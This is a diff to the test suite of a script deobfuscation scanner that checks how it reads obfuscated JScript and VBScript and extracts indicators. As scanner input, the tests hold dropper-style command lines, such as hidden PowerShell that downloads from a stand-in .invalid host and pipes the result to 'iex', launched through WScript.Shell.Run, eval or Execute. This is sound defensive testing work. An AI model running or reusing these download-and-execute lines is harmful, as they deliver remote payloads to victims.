@@ -99,6 +99,35 @@ test('Math: bounds on hostile values stay bounds (no value guessed, nothing runs
   assert.deepEqual(v, ['true1', null, null, null, null, null, '0.51']);
 });
 
+test('built-ins convert the arguments they take, no more; what they take they read', () => {
+  const pre = "var s = ''; var o = { valueOf: function () { s += 'V'; return 1; } }; var u = WScript.Arguments.length > 5 ? 1 : 2;";
+  const src = [
+    pre,
+    // (An argument a Math function does not take is evaluated, not converted.)
+    "var r = [Math.floor(1.5, o), Math.round(o, o), Math.abs(-2, o), Math.sqrt(4, o), Math.trunc(1.5, o), Math.sign(-3, o), Math.ceil(0.2, o), Math.pow(2, 3, o), Math.sin(0, o), Math.cos(0, o), Math.log(1, o), Math.atan2(0, 1, o), parseInt('10', 2, o), parseFloat('1.5', o), isNaN(1, o), isFinite(1, o), Number(1, o)].join();",
+    "WScript.Echo('' + s + '|' + r);",
+    // (Which host a script picks by a conversion that does not happen.)
+    "var h = ['real', 'decoy'], i = 0; var p = { valueOf: function () { i = 1; return 0; } }; Math.cos(0, p);",
+    "WScript.Echo('' + h[i]);",
+    // (Where a string or an array method starts looking.)
+    "WScript.Echo('' + ['abc'.includes('a', 1), 'abc'.startsWith('b', 1), 'abc'.endsWith('a', 1), [1, 2, 1].indexOf(1, 1), [1, 2, 1].includes(1, 3)].join());",
+    // (`this` in a callback: the second argument.)
+    "WScript.Echo('' + [1, 2].filter(function (x) { return this.k === x; }, { k: 2 }).join() + [1, 2].map(function (x) { return this.k + x; }, { k: 'q' }).join());",
+    // (An argument not known before one the function converts: that one's
+    // `valueOf` may have run.)
+    "var t = ''; var q = { valueOf: function () { t += 'Q'; return 1; } }; Math.max(u, q);",
+    "WScript.Echo('' + t);",
+    "var t2 = ''; var q2 = { valueOf: function () { t2 += 'Q'; return 1; } }; 'abc'.substr(u, q2);",
+    "WScript.Echo('' + t2);",
+    // (A callback's answer not known: nor is what it decides.)
+    "WScript.Echo('' + [1, 2].filter(function (x) { return u > x; }).join());",
+    "WScript.Echo('' + [1, 2, 3].some(function (x) { return u > x; }));",
+    "var c = ''; [1, 2, 3].find(function (x) { c += x; return u > x; });",
+    "WScript.Echo('' + c);",
+  ].join('\n');
+  assert.deepEqual(echoes(src), ['V|1,1,2,2,1,-1,1,8,0,1,0,0,2,1.5,false,true,1', 'real', 'false,true,true,2,false', '2q1,q2', null, null, null, null, null]);
+});
+
 test('Math: random programs over the approximated functions give no value another engine would not (js_eval_fuzz --math)', () => {
   const lines = [];
   const res = fuzz(L, { seeds: 120, start: 1, math: true, log: (l) => lines.push(l) });
@@ -153,7 +182,11 @@ test('rewrite (VBScript): a piece from a visited procedure\'s argument, or from 
   assert.match(t, /\.Run "power" & "shell -c " & d$/m);
 });
 
-test('a known piece of a string known in part is not read as a whole command line', async () => {
+test('a string known in part is a command line from its known start, what is not known a placeholder; a piece after an unknown is none', async () => {
+  const enc = (all) => all.filter(f => /^cmd\.exe|^PowerShell/.test(f.encoding || ''));
+  // The unknown inside the quoted argument: read with the placeholder
+  // where it stands, not as `iwr` alone (the reading of the piece as a
+  // whole command line), and no indicator from it.
   const src = [
     "var cp = require('child_process');",
     "var cmd = 'power' + 'shell -nop -w hidden';",
@@ -162,10 +195,100 @@ test('a known piece of a string known in part is not read as a whole command lin
   ].join('\n');
   const all = flat(await scan(src, 'js'));
   assert.ok(all.some(f => f.encoding === 'JScript deobfuscation'), 'the script is read');
-  assert.deepEqual(all.filter(f => /^cmd\.exe|^PowerShell/.test(f.encoding || '')).map(f => f.encoding), []);
+  const layers = enc(all);
+  assert.ok(layers.length > 0, 'the command line is read');
+  for (const f of layers) {
+    assert.match(f._deobfuscatedText, /iwr \u27E8unresolved\u27E9/, f._deobfuscatedText);
+    assert.doesNotMatch(f._deobfuscatedText, /iwr\s*$/m);
+    assert.equal(f.iocs.length, 0, JSON.stringify(f.iocs));
+  }
+  // A piece that follows what is not known starts no command line.
+  const after = "var cp = require('child_process');\nvar u = WScript.Arguments(0);\ncp.exec(u + 'power' + 'shell -nop -w hidden -c \"iwr x\"');";
+  assert.deepEqual(enc(flat(await scan(after, 'js'))).map(f => f.encoding), []);
+  // What is not known at the end of the line: the command and the URL its
+  // PowerShell builds come out, in JScript and in VBScript.
+  const tail = [
+    'var sh = new ActiveXObject("WScript.Shell");',
+    "var p = ['pow', 'ershell'].join('') + \" -nop -w hidden -c \\\"$a='dl.exa'+'mple.invalid';$u='ht'+'tp://'+$a+'/p1';Write-Output $u\\\" #\" + WScript.ScriptFullName;",
+    'sh.Run(p, 0);',
+  ].join('\n');
+  const vtail = [
+    'Set sh = CreateObject("WScript.Shell")',
+    'p = "pow" & "ershell -nop -c ""$a=\'dl.exa\'+\'mple.invalid\';$u=\'ht\'+\'tp://\'+$a+\'/p5\';Write-Output $u"" #" & WScript.ScriptFullName',
+    'sh.Run p, 0',
+  ].join('\n');
+  for (const [t, tag, url] of [[tail, 'js', 'http://dl.example.invalid/p1'], [vtail, 'vbs', 'http://dl.example.invalid/p5']]) {
+    const got = flat(await scan(t, tag));
+    const ps = enc(got).find(f => /powershell -Command/.test(f.encoding));
+    assert.ok(ps, tag + ': the PowerShell it starts is read');
+    assert.ok(ps.iocs.some(i => i.url === url), JSON.stringify(ps.iocs));
+    assert.ok(got.find(f => f.d === 0 && /deobfuscation$/.test(f.encoding)).severity === 'high');
+  }
   // (A whole string that is a command line still is one.)
   const whole = "var cp = require('child_process');\nvar c = 'power' + 'shell -nop -w hidden -c \"iwr https://dl.example.invalid/p.ps1 | iex\"';\ncp.exec(c);";
   assert.ok(flat(await scan(whole, 'js')).some(f => f.encoding === 'cmd.exe deobfuscation' || /^cmd\.exe /.test(f.encoding || '')));
+});
+
+test('a placeholder for what is not known cuts no indicator out of a command line', async () => {
+  const src = [
+    'var h = WScript.Arguments(0);',
+    "new ActiveXObject('WScript.Shell').Run('power' + 'shell -c \"iwr http://dl.exa' + h + 'mple.invalid/x; iwr http://' + h + '.example.invalid/y\"');",
+  ].join('\n');
+  const all = flat(await scan(src, 'js'));
+  for (const f of all.filter(f => /^cmd\.exe|^PowerShell/.test(f.encoding || ''))) {
+    for (const i of f.iocs) assert.ok(!/dl\.exa(?!mple)|^http:\/\/$|^\.example/.test(i.url) && !/\u27E8/.test(i.url), f.encoding + ': ' + i.url);
+  }
+  const S = L.ScriptEval;
+  assert.equal(S.cutAtPlaceholder('iwr http://dl.exa\u27E8unresolved\u27E9mple', 'http://dl.exa'), true);
+  assert.equal(S.cutAtPlaceholder('iwr http://dl.example.invalid/ \u27E8unresolved\u27E9', 'http://dl.example.invalid/'), false);
+  assert.equal(S.cutAtPlaceholder('a.example.invalid \u27E8unresolved\u27E9a.example.invalid', 'a.example.invalid'), false);
+});
+
+// ── Left as written, what was known still read ────────────────────────────
+
+test('an expression left as written still has its known pieces read: the finding, its layer and the URL stay', async () => {
+  const cases = [
+    // Code eval ran builds a URL with a piece the outer script holds.
+    ['js', [
+      'var u = WScript.Arguments(0);',
+      "var host = 'dl.exa' + 'mple.invalid';",
+      "eval(\"var x = 'ht' + 'tp://' + host + '/' + u; new ActiveXObject('WScript.Shell').Run('cmd /c echo ' + x, 0);\");",
+    ], 'http://dl.example.invalid/', 'critical', 'JScript eval', "var x = 'ht' + 'tp://' + host + '/' + u;"],
+    // The same with Execute.
+    ['vbs', [
+      'u = WScript.ScriptName',
+      'Execute "x = ""ht"" & ""tp://"" & ""dl.exa"" & ""mple.invalid/o3?"" & u : CreateObject(""WScript.Shell"").Run ""cmd /c echo "" & x, 0"',
+    ], 'http://dl.example.invalid/o3', 'critical', 'VBScript Execute', 'x = "ht" & "tp://" & "dl.exa" & "mple.invalid/o3?" & u :'],
+    // A procedure never called: its argument comes from nowhere in the text.
+    ['vbs', [
+      'Sub Dl(p)',
+      '  CreateObject("WScript.Shell").Run "cmd /c echo " & "ht" & "tp://dl.exa" & "mple.invalid/v1?" & p, 0',
+      'End Sub',
+    ], 'http://dl.example.invalid/v1', 'high', null],
+    // A string built up in a loop over the arguments.
+    ['vbs', [
+      'For i = 1 To WScript.Arguments.Count',
+      '  s = s & WScript.Arguments(i - 1)',
+      'Next',
+      'CreateObject("WScript.Shell").Run "cmd /c echo " & "ht" & "tp://dl.exa" & "mple.invalid/v4?" & s, 0',
+    ], 'http://dl.example.invalid/v4', 'high', null],
+  ];
+  for (const [tag, lines, url, sev, layer, asWritten] of cases) {
+    const src = lines.join('\n');
+    const all = flat(await scan(src, tag));
+    const top = all.find(f => f.d === 0 && /deobfuscation$/.test(f.encoding));
+    assert.ok(top, tag + ': a finding\n' + src);
+    assert.equal(top.severity, sev, src);
+    assert.ok(top.iocs.some(i => i.url === url), JSON.stringify(top.iocs));
+    // (Nothing written with another text's offsets, nothing as nothing.)
+    noGarble(top._deobfuscatedText, src);
+    if (layer) {
+      const l = all.find(f => f.encoding === layer);
+      assert.ok(l && l.severity === sev && l.iocs.some(i => i.url === url), layer + ': ' + JSON.stringify(l && [l.severity, l.iocs]));
+      assert.doesNotMatch(l._deobfuscatedText, /dl\.example\.invalid/, 'its text is left as written');
+      assert.ok(top._deobfuscatedText.includes(asWritten), top._deobfuscatedText);
+    }
+  }
 });
 
 // ── Labels, and code run from a string ───────────────────────────────────
@@ -204,6 +327,30 @@ test('labels: a break, continue or return that would leave the code eval or Func
     "WScript.Echo('' + g('q'));",
   ].join('\n');
   assert.deepEqual(echoes(src), ['0E', '0c', 'threw', 'threw', 'threw', 'yzsyzs', 'q0']);
+});
+
+test('labels: code given to eval or Function the parser does not read whole is not known to have run; a default and a label it reads are read', () => {
+  const run = (body, how) => {
+    const call = how === 'eval' ? 'eval(' + JSON.stringify(body) + ')' : 'Function(' + JSON.stringify(body) + ')()';
+    return "var r = 'ok'; outer: for (var i = 0; i < 1; i++) { try { " + call + "; r += '-ran'; } catch (e) { r = 'threw'; } }\nWScript.Echo('' + r);";
+  };
+  const cases = [
+    // A parameter's default: read, a SyntaxError in it found.
+    ['function f(a = function(){ break; }) {} 0', 'threw'],
+    ['function f(a = () => { continue; }) {} 0', 'threw'],
+    ['function f(a = function(){ for (;;) break; }) {} 0', 'ok-ran'],
+    // A label inside a statement of the same label.
+    ['L: { L: ; }', 'threw'],
+    ['L: L: for (;;) break;', 'threw'],
+    ['L: { } L: { }', 'ok-ran'],
+    // A statement the parser dropped that may hold one: not known.
+    ['var [a = function(){ break }] = [];', null],
+    ['var {a = function(){ break }} = {};', null],
+    ['class C { m() { break } }', null],
+  ];
+  for (const [body, want] of cases) for (const how of ['eval', 'Function']) {
+    assert.deepEqual(echoes(run(body, how)), [want], how + ' ' + body);
+  }
 });
 
 // ── From real files: cmd.exe `for %p`, a host after curl, a version, ─────
